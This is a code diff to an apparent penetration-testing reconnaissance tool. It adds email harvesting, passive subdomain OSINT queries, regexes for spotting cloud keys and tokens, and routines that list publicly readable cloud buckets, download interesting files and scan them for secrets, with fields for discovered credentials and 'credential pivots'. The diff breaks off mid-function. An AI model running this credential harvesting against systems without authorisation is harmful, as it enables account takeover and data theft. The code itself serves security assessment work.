@@ -48,19 +48,26 @@ def _ensure_venv():
         return
 
     script_path = Path(__file__).resolve()
-    venv_dir = script_path.parent / '.venv-quick_recon'
+    # Central, user-owned venv location shared by the va-pt tools, kept out of
+    # the execution directory and the repo tree. Override the base with VA_PT_VENV.
+    _base = os.environ.get('VA_PT_VENV') or os.path.join(
+        os.environ.get('XDG_CACHE_HOME') or os.path.join(os.path.expanduser('~'), '.cache'),
+        'va-pt', 'venvs')
+    venv_dir = Path(_base) / 'quick_recon'
     if os.name == 'nt':
         venv_python = venv_dir / 'Scripts' / 'python.exe'
     else:
         venv_python = venv_dir / 'bin' / 'python'
 
-    requirements = ['requests>=2.31.0', 'urllib3>=1.26.0', 'dnspython>=2.6.1']
-    import_check = 'import requests, urllib3, dns.resolver'
+    requirements = ['requests>=2.31.0', 'urllib3>=1.26.0', 'dnspython>=2.6.1',
+                    'boto3>=1.34.0', 'pyjwt>=2.8.0', 'cryptography>=42.0.0']
+    import_check = 'import requests, urllib3, dns.resolver, boto3, jwt, cryptography'
 
     # Create the venv on first run
     if not venv_python.exists():
         print(f"[i] Creating virtual environment at {venv_dir}")
         try:
+            venv_dir.parent.mkdir(parents=True, exist_ok=True)
             import venv as _venv
             _venv.EnvBuilder(with_pip=True).create(str(venv_dir))
         except Exception as e:
@@ -128,21 +135,45 @@ class Colors:
     UNDERLINE = '\033[4m'
 
 class ReconAutomation:
-    # Shared secret-detection regexes (used by GitHub scanning and cloud content scanning)
+    # Shared secret-detection regexes (used by GitHub scanning and cloud content scanning).
+    # Detection only; usable-credential assembly is a separate concern.
     SENSITIVE_PATTERNS = {
-        'aws_access_key': r'AKIA[0-9A-Z]{16}',
-        'aws_secret_key': r'aws_secret_access_key.*?["\']([^"\']{40})["\']',
-        'private_key': r'-----BEGIN (RSA|DSA|EC|OPENSSH) PRIVATE KEY-----',
-        'api_key': r'api[_-]?key.*?["\']([a-zA-Z0-9_\-]{20,})["\']',
-        'password': r'password.*?["\']([^"\']{8,})["\']',
-        'database_url': r'(postgresql|mysql|mongodb)://[^\s]+',
-        'jwt_token': r'eyJ[A-Za-z0-9-_=]+\.[A-Za-z0-9-_=]+\.?[A-Za-z0-9-_.+/=]*',
-        'slack_token': r'xox[baprs]-[0-9]{10,12}-[0-9]{10,12}-[a-zA-Z0-9]{24,32}',
-        'google_api': r'AIza[0-9A-Za-z\\-_]{35}',
-        's3_bucket': r'[a-z0-9.-]+\.s3\.amazonaws\.com',
-        'azure_storage': r'[a-z0-9]+\.blob\.core\.windows\.net',
-        'gcp_bucket': r'[a-z0-9._-]+\.storage\.googleapis\.com'
+        # AWS
+        'aws_access_key': r'(?<![A-Z0-9])(AKIA|ASIA|AGPA|AIDA|AROA|ANPA|ANVA)[0-9A-Z]{16}(?![A-Z0-9])',
+        'aws_secret_key': r'(?i)aws_secret_access_key\s*[=:]\s*["\']?([A-Za-z0-9/+=]{40})["\']?',
+        # Keys and certificates
+        'private_key': r'-----BEGIN (?:RSA |DSA |EC |OPENSSH |PGP )?PRIVATE KEY-----',
+        # GCP
+        'gcp_service_account': r'"type"\s*:\s*"service_account"',
+        'google_api': r'AIza[0-9A-Za-z\-_]{35}',
+        # Azure
+        'azure_storage_key': r'(?i)AccountKey=([A-Za-z0-9/+]{86,88}==)',
+        'azure_conn_string': r'(?i)DefaultEndpointsProtocol=https?;AccountName=[^;]+;AccountKey=[^;]+',
+        'azure_sas': r'(?i)[?&]sig=[A-Za-z0-9%/+]{20,}[^ \n"\']*',
+        # Tokens
+        'slack_token': r'xox[baprs]-[0-9]{10,13}-[0-9]{10,13}-[a-zA-Z0-9]{24,34}',
+        'github_token': r'gh[pousr]_[A-Za-z0-9]{36,}',
+        'jwt_token': r'eyJ[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-+/=]*',
+        # Databases with embedded credentials
+        'database_url': r'(?i)(postgresql|postgres|mysql|mongodb(?:\+srv)?|redis|amqp)://[^:@\s/]+:[^@\s/]+@[^\s"\']+',
+        # Generic key/secret assignments
+        'api_key': r'(?i)(?:api[_-]?key|apikey|access[_-]?token)\s*[=:]\s*["\']([A-Za-z0-9_\-]{24,})["\']',
+        'password': r'(?i)(?:secret|client[_-]?secret|passwd|password)\s*[=:]\s*["\']([^"\'\s]{10,})["\']',
     }
+
+    # Types trusted on a pattern hit alone; everything else is false-positive filtered.
+    HIGH_CONFIDENCE_TYPES = {
+        'aws_access_key', 'private_key', 'gcp_service_account', 'azure_storage_key',
+        'azure_conn_string', 'slack_token', 'google_api', 'github_token', 'database_url',
+    }
+
+    PASSWORD_FALSE_POSITIVES = [
+        'password:', 'password =', 'password">', 'your password', 'enter password',
+        'password must', 'password field', 'password input', 'password strength',
+        'password policy', 'password requirements', 'example password',
+        'test password', 'sample password', 'placeholder="password"',
+        'type="password"', 'changeme', '<password>', '{{', '${', 'xxxxx',
+    ]
 
     # Max unknown-type files to pull per bucket when download_unknown_files is enabled
     UNKNOWN_DOWNLOAD_CAP = 10
@@ -258,6 +289,8 @@ class ReconAutomation:
                     's3_buckets': {},
                     'azure_storage': {},
                     'gcp_storage': {},
+                    'discovered_credentials': [],
+                    'credential_pivots': [],
                     'github_secrets': {},
                     'linkedin_intel': {},
                     'asn_data': {},
@@ -5645,6 +5678,28 @@ class ReconAutomation:
             # Return None only if absolutely nothing found
             return tech_info if (tech_info['headers'] or tech_info.get('detected_technologies') or tech_info.get('vpn_appliance') or tech_info['services_by_port']) else None
 
+    def _clean_email(self, raw):
+                """Normalize a harvested address and reject junk. Web and dork
+                sources leak URL-encoded fragments (%22 is a quote, %20 a space),
+                so decode first, strip wrapping punctuation, then require a sane
+                mailbox: a plain local part and a dotted domain. Returns the
+                lowercased address, or None when it is not a real email."""
+                from urllib.parse import unquote
+                if not raw:
+                    return None
+                e = unquote(str(raw)).strip()
+                if e.lower().startswith('mailto:'):
+                    e = e[7:]
+                e = e.strip().strip('"\'<>()[]').strip()
+                if e.count('@') != 1:
+                    return None
+                local, _, domain = e.partition('@')
+                if not re.fullmatch(r'[A-Za-z0-9._+\-]+', local or ''):
+                    return None
+                if not re.fullmatch(r'[A-Za-z0-9.\-]+\.[A-Za-z]{2,}', domain or ''):
+                    return None
+                return e.lower()
+
     def email_harvesting(self):
                 """Harvest email addresses from multiple public sources"""
                 self.print_section("EMAIL ADDRESS HARVESTING")
@@ -5687,34 +5742,49 @@ class ReconAutomation:
                     email_sources[email] = email_sources.get(email, []) + ['pgp_keyserver']
                 self.print_success(f"Found {len(pgp_emails)} emails from PGP servers")
 
+                # Method 5: Passive OSINT sources (subdomains plus incidental emails).
+                # These are the sources theHarvester uniquely aggregated; their real
+                # yield is hosts, which enrich DNS, with occasional emails.
+                self.print_info("Querying passive OSINT sources (certspotter, hackertarget, otx, rapiddns, urlscan)...")
+                passive_emails, passive_hosts = self._query_passive_osint()
+                for email in passive_emails:
+                    emails.add(email)
+                    email_sources[email] = email_sources.get(email, []) + ['passive_osint']
+                self.print_success(f"Found {len(passive_emails)} email(s) from passive OSINT sources")
+                if passive_hosts:
+                    self._merge_passive_hosts(passive_hosts)
+                    self.print_success(f"Passive OSINT surfaced {len(passive_hosts)} host(s), merged into DNS results")
+
                 # Exclusion list
                 excluded_addresses = {
                     'cmartorella@edge-security.com',
                 }
 
-                # Filter emails
+                # Filter emails: clean and validate each, keep the target domain,
+                # and carry the source labels onto the cleaned address.
                 filtered_emails = []
+                cleaned_sources = {}
+                target_domain_lower = self.domain.lower()
 
                 for email in emails:
-                    email_lower = email.lower()
-
-                    if email_lower in excluded_addresses:
+                    cleaned = self._clean_email(email)
+                    if not cleaned or cleaned in excluded_addresses:
                         continue
-                    if len(email) > 100:
-                        continue
-                    if email.count('@') != 1:
+                    if len(cleaned) > 100:
                         continue
 
-                    local, domain = email.split('@')
+                    local, domain = cleaned.split('@')
 
                     if len(local) == 32 and all(c in '0123456789abcdef' for c in local):
                         continue
 
-                    domain_lower = domain.lower()
-                    target_domain_lower = self.domain.lower()
-
-                    if domain_lower == target_domain_lower or domain_lower.endswith(f'.{target_domain_lower}'):
-                        filtered_emails.append(email)
+                    if domain == target_domain_lower or domain.endswith(f'.{target_domain_lower}'):
+                        if cleaned not in filtered_emails:
+                            filtered_emails.append(cleaned)
+                        bucket = cleaned_sources.setdefault(cleaned, [])
+                        for s in email_sources.get(email, []):
+                            if s not in bucket:
+                                bucket.append(s)
 
                 # Detect email pattern
                 email_pattern = self._detect_email_pattern(filtered_emails)
@@ -5722,7 +5792,7 @@ class ReconAutomation:
                 # Store results
                 self.results['email_addresses'] = sorted(filtered_emails)
                 self.results['email_pattern'] = email_pattern
-                self.results['email_sources'] = {e: email_sources.get(e, []) for e in filtered_emails}
+                self.results['email_sources'] = {e: cleaned_sources.get(e, []) for e in filtered_emails}
 
                 self.print_success(f"\nTotal unique email addresses found: {len(filtered_emails)}")
 
@@ -5733,7 +5803,7 @@ class ReconAutomation:
                 if filtered_emails:
                     self.print_info(f"\nEmails from target domain ({self.domain}):")
                     for email in sorted(filtered_emails):
-                        sources = email_sources.get(email, [])
+                        sources = cleaned_sources.get(email, [])
                         self.print_info(f"  {email} (from: {', '.join(sources)})")
                 else:
                     self.print_warning(f"No emails found for target domain ({self.domain})")
@@ -5962,6 +6032,93 @@ class ReconAutomation:
                 'examples': examples[best_pattern[0]][:5]
             }
 
+    def _query_passive_osint(self) -> tuple:
+                """Pull subdomains and incidental emails from the passive OSINT
+                sources theHarvester used to aggregate: certspotter, hackertarget,
+                otx, rapiddns and urlscan. Fail-soft per source; returns
+                (emails, hosts). Hosts are the real yield and enrich DNS; emails
+                are filtered to the target domain by the caller."""
+                domain = self.domain.lower()
+                emails, hosts = set(), set()
+                email_re = re.compile(r'\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\b')
+                host_re = re.compile(r'(?:[a-z0-9_](?:[a-z0-9_-]{0,61}[a-z0-9])?\.)+' + re.escape(domain),
+                                     re.IGNORECASE)
+
+                def add_host(h):
+                    h = (h or '').strip().lower().lstrip('*.').rstrip('.')
+                    if h == domain or h.endswith('.' + domain):
+                        hosts.add(h)
+
+                # certspotter: CT issuances expanded to dns_names
+                try:
+                    r = self.session.get(
+                        f"https://api.certspotter.com/v1/issuances?domain={domain}"
+                        f"&include_subdomains=true&expand=dns_names", timeout=15)
+                    if r.status_code == 200:
+                        for cert in r.json():
+                            for name in cert.get('dns_names', []):
+                                add_host(name)
+                    elif r.status_code == 429:
+                        self.print_warning("  certspotter rate-limited")
+                except Exception as e:
+                    self.print_warning(f"  certspotter query failed: {e}")
+
+                # hackertarget: host,ip lines
+                try:
+                    r = self.session.get(f"https://api.hackertarget.com/hostsearch/?q={domain}", timeout=15)
+                    low = r.text.lower() if r.status_code == 200 else ''
+                    if low and 'error' not in low and 'api count' not in low:
+                        for line in r.text.splitlines():
+                            add_host(line.split(',')[0])
+                except Exception as e:
+                    self.print_warning(f"  hackertarget query failed: {e}")
+
+                # otx: passive DNS, then whois for registrant emails
+                try:
+                    r = self.session.get(
+                        f"https://otx.alienvault.com/api/v1/indicators/domain/{domain}/passive_dns", timeout=15)
+                    if r.status_code == 200:
+                        for rec in r.json().get('passive_dns', []):
+                            add_host(str(rec.get('hostname', '')))
+                except Exception as e:
+                    self.print_warning(f"  otx passive_dns query failed: {e}")
+                try:
+                    r = self.session.get(
+                        f"https://otx.alienvault.com/api/v1/indicators/domain/{domain}/whois", timeout=15)
+                    if r.status_code == 200:
+                        emails.update(email_re.findall(r.text))
+                except Exception as e:
+                    self.print_warning(f"  otx whois query failed: {e}")
+
+                # rapiddns: subdomain table (HTML)
+                try:
+                    r = self.session.get(f"https://rapiddns.io/subdomain/{domain}?full=1", timeout=20)
+                    if r.status_code == 200:
+                        for h in host_re.findall(r.text):
+                            add_host(h)
+                except Exception as e:
+                    self.print_warning(f"  rapiddns query failed: {e}")
+
+                # urlscan: page domains and incidental emails from indexed scans
+                try:
+                    r = self.session.get(f"https://urlscan.io/api/v1/search/?q=domain:{domain}&size=100", timeout=20)
+                    if r.status_code == 200:
+                        for res in r.json().get('results', []):
+                            add_host(str((res.get('page') or {}).get('domain') or ''))
+                except Exception as e:
+                    self.print_warning(f"  urlscan query failed: {e}")
+
+                return emails, hosts
+
+    def _merge_passive_hosts(self, hosts):
+                """Merge passively discovered hosts into the DNS results as an
+                additive, unresolved set; downstream consumers of 'resolved' are
+                untouched."""
+                dns = self.results.setdefault('dns_enumeration', {})
+                existing = set(dns.get('passive_subdomains', []))
+                existing.update(h for h in hosts if h)
+                dns['passive_subdomains'] = sorted(existing)
+
     def _run_theharvester(self) -> List[str]:
                 """Run theHarvester tool"""
                 emails = []
@@ -5972,7 +6129,7 @@ class ReconAutomation:
 
                 try:
                     # Use specific fast sources instead of 'all' to avoid timeout
-                    fast_sources = 'baidu,bing,certspotter,crtsh,duckduckgo,hackertarget,otx,rapiddns,threatcrowd,urlscan,yahoo'
+                    fast_sources = 'baidu,certspotter,crtsh,duckduckgo,hackertarget,mojeek,otx,rapiddns,urlscan,yahoo'
 
                     self.print_info("Running theHarvester with fast sources (this may take 2-3 minutes)...")
 
@@ -5994,6 +6151,33 @@ class ReconAutomation:
 
                         # theHarvester writes to both stdout and stderr, check both
                         output = result.stdout + result.stderr
+
+                        # It refuses the whole run if any one source has been dropped
+                        # upstream. Take the named ones out and try once more.
+                        dropped = re.search(r'engines are not supported: \{([^}]*)\}', output)
+                        if dropped:
+                            bad = set(re.findall(r"'([^']+)'", dropped.group(1)))
+                            keep = [s for s in fast_sources.split(',') if s not in bad]
+                            self.print_warning("theHarvester no longer supports: "
+                                               f"{', '.join(sorted(bad))}. Retrying without them.")
+                            command[command.index('-b') + 1] = ','.join(keep)
+                            result = subprocess.run(command, capture_output=True, text=True,
+                                                    timeout=300, check=False)
+                            output = result.stdout + result.stderr
+
+                        # Detect an environment/interpreter mismatch (e.g. a Python
+                        # floor the system interpreter does not meet, or theHarvester's
+                        # package not importable) and skip cleanly rather than scraping
+                        # a traceback for "emails".
+                        low = output.lower()
+                        if ('requires python' in low or 'from theharvester import' in low
+                                or 'modulenotfounderror' in low
+                                or (result.returncode != 0 and 'importerror' in low)):
+                            self.print_warning("theHarvester could not run in this environment "
+                                               "(interpreter or dependency mismatch). Install it in its own "
+                                               "venv/pipx and point THEHARVESTER_BIN at the binary. Skipping "
+                                               "theHarvester; other email sources still run.")
+                            return []
 
                         if output:
                             # Extract emails from output
@@ -6019,71 +6203,36 @@ class ReconAutomation:
                 return list(set(emails))  # Return unique emails
 
     def _locate_theharvester(self) -> Optional[str]:
-                """Locate theHarvester installation using system tools"""
-                # Try standard PATH lookup first
-                for cmd in ['theHarvester.py', 'theHarvester', 'theharvester']:
-                    path = shutil.which(cmd)
-                    if path:
-                        return path
+                """Locate theHarvester, preferring an explicitly configured binary.
 
-                # Check if locate command exists, install if missing
-                if not shutil.which('locate'):
-                    self.print_warning("'locate' command not found. Installing mlocate...")
-                    try:
-                        # Try to install mlocate
-                        install_result = subprocess.run(
-                            ['sudo', 'apt-get', 'install', '-y', 'mlocate'],
-                            capture_output=True,
-                            text=True,
-                            timeout=120
-                        )
-                        if install_result.returncode == 0:
-                            self.print_success("mlocate installed successfully")
-                            # Update the database
-                            self.print_info("Updating mlocate database...")
-                            subprocess.run(['sudo', 'updatedb'], timeout=60)
-                            self.print_success("Database updated")
-                        else:
-                            self.print_error("Failed to install mlocate - falling back to find command")
-                            # Fall back to find only if installation failed
-                            return self._find_theharvester_with_find()
-                    except Exception as e:
-                        self.print_error(f"mlocate installation failed: {e} - falling back to find command")
-                        return self._find_theharvester_with_find()
+                Resolution order: THEHARVESTER_BIN env var, then config
+                'theharvester_path', then the theHarvester console script on PATH,
+                then a couple of conventional dedicated-venv locations. theHarvester
+                carries a hard Python floor and a heavy dependency tree, so it should
+                live in its own environment (pipx or a dedicated venv) and be pointed
+                to here rather than guessed and launched with the system interpreter."""
+                configured = os.environ.get('THEHARVESTER_BIN')
+                if not configured and isinstance(getattr(self, 'config', None), dict):
+                    configured = self.config.get('theharvester_path')
+                if configured and Path(configured).exists():
+                    return configured
 
-                # Try locate command (either was already installed or just installed)
-                try:
-                    output = self.run_command(['locate', 'theHarvester.py'], timeout=10)
-                    if output:
-                        # Get first result that's executable or readable
-                        for line in output.strip().split('\n'):
-                            if line and Path(line).exists():
-                                return line
-                except Exception as e:
-                    self.print_warning(f"locate command failed: {e}")
+                # Console script on PATH self-selects its own interpreter via shebang.
+                for cmd in ('theHarvester', 'theharvester'):
+                    found = shutil.which(cmd)
+                    if found:
+                        return found
 
+                # Conventional locations for a dedicated pipx/venv install.
+                for p in (Path.home() / '.local' / 'bin' / 'theHarvester',
+                          Path('/opt/theHarvester/bin/theHarvester')):
+                    if p.exists():
+                        return str(p)
+
+                self.print_warning("theHarvester not found. Set THEHARVESTER_BIN or 'theharvester_path' in "
+                                   "the config to its binary, or install it in its own environment "
+                                   "(vapt-installer.py, OSINT category).")
                 return None
-
-    def _find_theharvester_with_find(self) -> Optional[str]:
-            """Use find command to locate theHarvester (slow fallback method)"""
-            self.print_info("Searching for theHarvester with find command (may be slow)...")
-            try:
-                for base_dir in ['/usr', '/opt', str(Path.home())]:
-                    output = self.run_command([
-                        'find', base_dir,
-                        '-name', 'theHarvester.py',
-                        '-type', 'f',
-                        '-readable'
-                    ], timeout=30)
-                    if output:
-                        # Return first valid result
-                        for line in output.strip().split('\n'):
-                            if line and Path(line).exists():
-                                return line
-            except Exception as e:
-                self.print_warning(f"find command failed: {e}")
-
-            return None
 
     def _scrape_emails_from_web(self) -> List[str]:
                     """Crawl company website to discover email addresses with prioritized targeting and early termination"""
@@ -6294,82 +6443,46 @@ class ReconAutomation:
 
                     return list(emails)
 
+    @staticmethod
+    def _norm_match(m):
+        """Reduce a regex findall result to the meaningful string. Grouped
+        patterns yield tuples; take the last non-empty group."""
+        if isinstance(m, tuple):
+            return next((x for x in reversed(m) if x), m[0] if m else '')
+        return m
+
+    @staticmethod
+    def _mask_secret(s, keep: int = 4) -> str:
+        """Mask a detected secret for at-rest display, keeping a short tail.
+        The asterisk run is capped so long values stay readable."""
+        s = s or ''
+        if len(s) <= keep:
+            return '*' * len(s)
+        return f"{'*' * min(len(s) - keep, 12)}{s[-keep:]}"
+
     def _is_real_secret(self, secret_type: str, matches: list, content: str) -> bool:
-                """Determine if detected pattern is likely a real secret vs false positive"""
+                """Filter likely-real secrets from false positives. Shared by the
+                GitHub and cloud content scanners."""
+                norm = [self._norm_match(m) for m in matches]
 
-                # These patterns are high-confidence and rarely false positives
-                high_confidence = {'aws_access_key', 'private_key', 'jwt_token', 'slack_token', 'google_api'}
-
-                if secret_type in high_confidence:
+                if secret_type in self.HIGH_CONFIDENCE_TYPES:
                     return True
 
-                # For password patterns, check context to avoid false positives
+                low = content.lower()
                 if secret_type == 'password':
-                    # Common false positives
-                    false_positive_contexts = [
-                        'password:',  # Documentation
-                        'password =',  # Example code
-                        'password">',  # HTML
-                        'your password',  # Instructions
-                        'enter password',  # UI text
-                        'password must',  # Validation rules
-                        'password field',  # Documentation
-                        'password input',  # UI reference
-                        'password strength',  # Validation
-                        'password policy',  # Documentation
-                        'password requirements',  # Documentation
-                        'example password',  # Documentation
-                        'test password',  # Test data
-                        'sample password',  # Example
-                        'placeholder="password"',  # HTML
-                        'type="password"'  # HTML
-                    ]
-
-                    content_lower = content.lower()
-                    # If any false positive context found, likely not a real secret
-                    if any(fp in content_lower for fp in false_positive_contexts):
+                    if any(fp in low for fp in self.PASSWORD_FALSE_POSITIVES):
                         return False
-
-                    # Check if it's in a comment
-                    for match in matches:
-                        # Find the line containing the match
-                        lines = content.split('\n')
-                        for line in lines:
-                            if match in line:
-                                line_stripped = line.strip()
-                                # Skip if it's a comment
-                                if line_stripped.startswith('#') or line_stripped.startswith('//') or line_stripped.startswith('*'):
-                                    return False
-                                # Skip if it's in documentation/markdown
-                                if '```' in content or line.startswith('>'):
-                                    return False
-
-                # For API keys, check if they look valid
-                if secret_type == 'api_key':
-                    # Real API keys are usually longer and more random
-                    for match in matches:
-                        if len(match) < 20:  # Too short to be real
+                if secret_type in ('api_key', 'password'):
+                    for mm in norm:
+                        if len(mm) < 12:
                             return False
-                        # Check for common placeholder patterns
-                        if 'xxx' in match.lower() or 'your_api_key' in match.lower() or 'example' in match.lower():
+                        if any(t in mm.lower() for t in ('xxx', 'your_', 'example', 'changeme', 'placeholder')):
                             return False
-
-                # Database URLs in examples are common
-                if secret_type == 'database_url':
-                    for match in matches:
-                        if 'localhost' in match or '127.0.0.1' in match or 'example' in match:
-                            return False
-
-                # S3 buckets and cloud storage might be documentation
-                if secret_type in {'s3_bucket', 'azure_storage', 'gcp_bucket'}:
-                    # If there are many matches, likely documentation
-                    if len(matches) > 5:
-                        return False
-
                 return True
 
     def _scan_file_for_secrets(self, file_path, source_ref: str) -> list:
-                """Scan a downloaded file's content for secrets using shared patterns. Returns [{type, count}]."""
+                """Scan a downloaded file's content for secrets using shared patterns.
+                Returns [{type, count, samples}] with masked samples."""
                 findings = []
                 try:
                     p = Path(file_path)
@@ -6392,15 +6505,797 @@ class ReconAutomation:
                     except Exception:
                         continue
                     if matches and self._is_real_secret(secret_type, matches, content):
-                        findings.append({'type': secret_type, 'count': len(matches)})
+                        norm = [self._norm_match(m) for m in matches]
+                        findings.append({'type': secret_type, 'count': len(norm),
+                                         'samples': [self._mask_secret(x) for x in norm[:3]]})
 
                 if findings:
                     self.print_warning(f"  Secrets detected in {source_ref}: {', '.join(f['type'] for f in findings)}")
                 return findings
 
+    # -- cloud storage: explicit targeting, object URLs, paginated listing ----
+
+    def _normalize_cloud_target(self, url):
+        """Turn an explicit bucket/container URL into a provider hit descriptor.
+
+        Resolves provider, name, container and a per-hit object_base so object
+        URLs are built against the endpoint that actually served the listing
+        (AWS virtual-host or path style, GCS, Azure Blob, and S3 clones such as
+        DigitalOcean Spaces, MinIO and Wasabi). Returns None if unparseable.
+        """
+        from urllib.parse import urlparse, urlunparse
+        try:
+            if '://' not in url:
+                url = 'https://' + url
+            p = urlparse(url)
+            host = p.netloc.lower()
+            if not host:
+                return None
+
+            if host.endswith('blob.core.windows.net'):
+                account = host.split('.')[0]
+                seg = p.path.strip('/').split('/')[0] if p.path.strip('/') else '$root'
+                return {
+                    'provider': 'azure', 'account': account, 'container': seg,
+                    'url': f"https://{account}.blob.core.windows.net/{seg}?restype=container&comp=list",
+                    'object_base': f"https://{account}.blob.core.windows.net/{seg}",
+                    'status': 'Public Read', 'explicit': True,
+                }
+
+            if host.endswith('storage.googleapis.com') or host.endswith('storage.cloud.google.com'):
+                if host.startswith('storage.'):
+                    name = p.path.strip('/').split('/')[0] if p.path.strip('/') else ''
+                else:
+                    name = host.split('.')[0]
+                if not name:
+                    return None
+                return {
+                    'provider': 'gcp', 'bucket': name,
+                    'url': f"https://storage.googleapis.com/{name}/",
+                    'object_base': f"https://storage.googleapis.com/{name}",
+                    'status': 'Public Read', 'explicit': True,
+                }
+
+            if host.endswith('amazonaws.com'):
+                if host.split('.')[0] == 's3':
+                    name = p.path.strip('/').split('/')[0] if p.path.strip('/') else ''
+                    if not name:
+                        return None
+                    return {
+                        'provider': 's3', 'bucket': name,
+                        'url': f"https://{host}/{name}/", 'object_base': f"https://{host}/{name}",
+                        'status': 'Public Read', 'explicit': True,
+                    }
+                name = host.split('.')[0]
+                return {
+                    'provider': 's3', 'bucket': name,
+                    'url': f"https://{host}/", 'object_base': f"https://{host}",
+                    'status': 'Public Read', 'explicit': True,
+                }
+
+            path = (p.path if p.path.endswith('/') else p.path + '/') or '/'
+            base = urlunparse((p.scheme, p.netloc, path, '', '', ''))
+            path_seg = p.path.strip('/').split('/')[0] if p.path.strip('/') else ''
+            name = path_seg or host.split('.')[0]
+            return {
+                'provider': 's3', 'bucket': name,
+                'url': base, 'object_base': base.rstrip('/'),
+                'status': 'Public Read', 'explicit': True,
+            }
+        except Exception:
+            return None
+
+    def _cloud_object_url(self, hit, key):
+        """Build an object URL for a listed key against the hit's object_base.
+
+        Falls back to provider defaults for older discovery descriptors that
+        carry no object_base."""
+        from urllib.parse import quote
+        base = hit.get('object_base')
+        if base:
+            return base.rstrip('/') + '/' + quote(key)
+        if hit.get('account'):
+            return f"https://{hit['account']}.blob.core.windows.net/{hit.get('container','')}/{quote(key)}"
+        name = hit.get('bucket', '')
+        if hit.get('provider') == 'gcp':
+            return f"https://storage.googleapis.com/{name}/{quote(key)}"
+        return f"https://{name}.s3.amazonaws.com/{quote(key)}"
+
+    @staticmethod
+    def _strip_xml_ns(tag):
+        return tag.split('}', 1)[-1] if '}' in tag else tag
+
+    def _list_s3_like(self, base_url, object_base=None):
+        """Walk an S3-compatible XML listing (S3/GCS/Spaces/MinIO/Wasabi) with
+        marker pagination. Returns [{key, size, last_modified, url}]."""
+        import xml.etree.ElementTree as ET
+        objects = []
+        marker = ''
+        hit = {'object_base': object_base or base_url.rstrip('/')}
+        while True:
+            params = {'marker': marker} if marker else {}
+            try:
+                r = self.session.get(base_url, params=params, timeout=15, verify=False)
+            except Exception as e:
+                self.print_error(f"  listing fetch failed: {e}")
+                break
+            if r.status_code != 200:
+                self.print_warning(f"  listing returned HTTP {r.status_code}")
+                break
+            try:
+                root = ET.fromstring(r.content)
+            except ET.ParseError:
+                for k in re.findall(r'<Key>([^<]+)</Key>', r.text):
+                    objects.append({'key': k, 'size': 0, 'last_modified': 'Unknown',
+                                    'url': self._cloud_object_url(hit, k)})
+                break
+            if self._strip_xml_ns(root.tag) != 'ListBucketResult':
+                break
+            last_key = None
+            truncated = False
+            next_marker = None
+            for el in root:
+                nm = self._strip_xml_ns(el.tag)
+                if nm == 'Contents':
+                    key = size = lm = None
+                    for ch in el:
+                        cn = self._strip_xml_ns(ch.tag)
+                        if cn == 'Key':
+                            key = ch.text
+                        elif cn == 'Size':
+                            size = ch.text
+                        elif cn == 'LastModified':
+                            lm = ch.text
+                    if key is not None:
+                        last_key = key
+                        objects.append({'key': key,
+                                        'size': int(size) if size and size.isdigit() else 0,
+                                        'last_modified': lm or 'Unknown',
+                                        'url': self._cloud_object_url(hit, key)})
+                elif nm == 'IsTruncated':
+                    truncated = (el.text or '').strip().lower() == 'true'
+                elif nm == 'NextMarker':
+                    next_marker = el.text
+            if not truncated:
+                break
+            marker = next_marker or last_key
+            if not marker:
+                break
+        return objects
+
+    def _list_azure(self, account, container, object_base=None):
+        """Walk an Azure Blob container listing with marker pagination.
+        Returns [{name, size, last_modified, url}]."""
+        import xml.etree.ElementTree as ET
+        objects = []
+        marker = ''
+        hit = {'account': account, 'container': container}
+        if object_base:
+            hit['object_base'] = object_base
+        while True:
+            params = {'restype': 'container', 'comp': 'list'}
+            if marker:
+                params['marker'] = marker
+            url = f"https://{account}.blob.core.windows.net/{container}"
+            try:
+                r = self.session.get(url, params=params, timeout=15, verify=False)
+            except Exception as e:
+                self.print_error(f"  listing fetch failed: {e}")
+                break
+            if r.status_code != 200:
+                self.print_warning(f"  listing returned HTTP {r.status_code}")
+                break
+            try:
+                root = ET.fromstring(r.content)
+            except ET.ParseError:
+                for n in re.findall(r'<Name>([^<]+)</Name>', r.text):
+                    objects.append({'name': n, 'size': 0, 'last_modified': 'Unknown',
+                                    'url': self._cloud_object_url(hit, n)})
+                break
+            next_marker = None
+            for el in root.iter():
+                nm = self._strip_xml_ns(el.tag)
+                if nm == 'Blob':
+                    name = ''
+                    size = 0
+                    for ch in el.iter():
+                        cn = self._strip_xml_ns(ch.tag)
+                        if cn == 'Name':
+                            name = ch.text or ''
+                        elif cn == 'Content-Length':
+                            size = int(ch.text) if (ch.text or '').isdigit() else 0
+                    if name:
+                        objects.append({'name': name, 'size': size, 'last_modified': 'Unknown',
+                                        'url': self._cloud_object_url(hit, name)})
+                elif nm == 'NextMarker':
+                    next_marker = (el.text or '').strip()
+            if not next_marker:
+                break
+            marker = next_marker
+        return objects
+
+    def _retrieve_and_scan_objects(self, hit, files, prov, label):
+        """Classify listed objects, download the interesting ones, scan for secrets.
+
+        Shared by the S3, GCP and Azure analyzers. Interest is decided by
+        _is_sensitive_file; unknown types are logged to the manifest and only
+        downloaded when download_unknown_files is set, capped at
+        UNKNOWN_DOWNLOAD_CAP. Masked secret findings are recorded on the hit."""
+        hit['file_count'] = len(files)
+        if not files:
+            self.print_warning(f"  {label}: no objects listed (empty or not listable)")
+            return
+        total_kb = sum(f.get('size', 0) for f in files) / 1024
+        self.print_success(f"  {label}: {len(files)} object(s) ({total_kb:.1f}KB total)")
+
+        sensitive = []
+        unknown = []
+        for f in files:
+            name = f.get('key') or f.get('name') or ''
+            if name.endswith('/'):
+                continue
+            should, category, reason = self._is_sensitive_file(name)
+            if should:
+                sensitive.append((f, reason))
+            elif category == 'UNKNOWN':
+                unknown.append(f)
+
+        if unknown:
+            self._write_unknown_manifest(f"{prov}:{label}", hit.get('url', ''), unknown)
+            if self.download_unknown_files:
+                for f in unknown[:self.UNKNOWN_DOWNLOAD_CAP]:
+                    sensitive.append((f, 'Unknown file type (forced)'))
+
+        if not sensitive:
+            self.print_info(f"  {label}: no interesting objects to retrieve")
+            return
+
+        self.print_info(f"  {label}: {len(sensitive)} interesting object(s) to retrieve")
+        download_dir = self.output_dir / f"{prov}_downloads" / label
+        download_dir.mkdir(parents=True, exist_ok=True)
+        downloaded = 0
+        for f, reason in sensitive[:100]:
+            name = f.get('key') or f.get('name') or ''
+            file_name = name.split('/')[-1]
+            if not file_name:
+                continue
+            output_path = download_dir / file_name
+            if self._download_file(f.get('url', ''), output_path):
+                downloaded += 1
+                findings = self._scan_file_for_secrets(output_path, f"{prov}:{label}/{name}")
+                if findings:
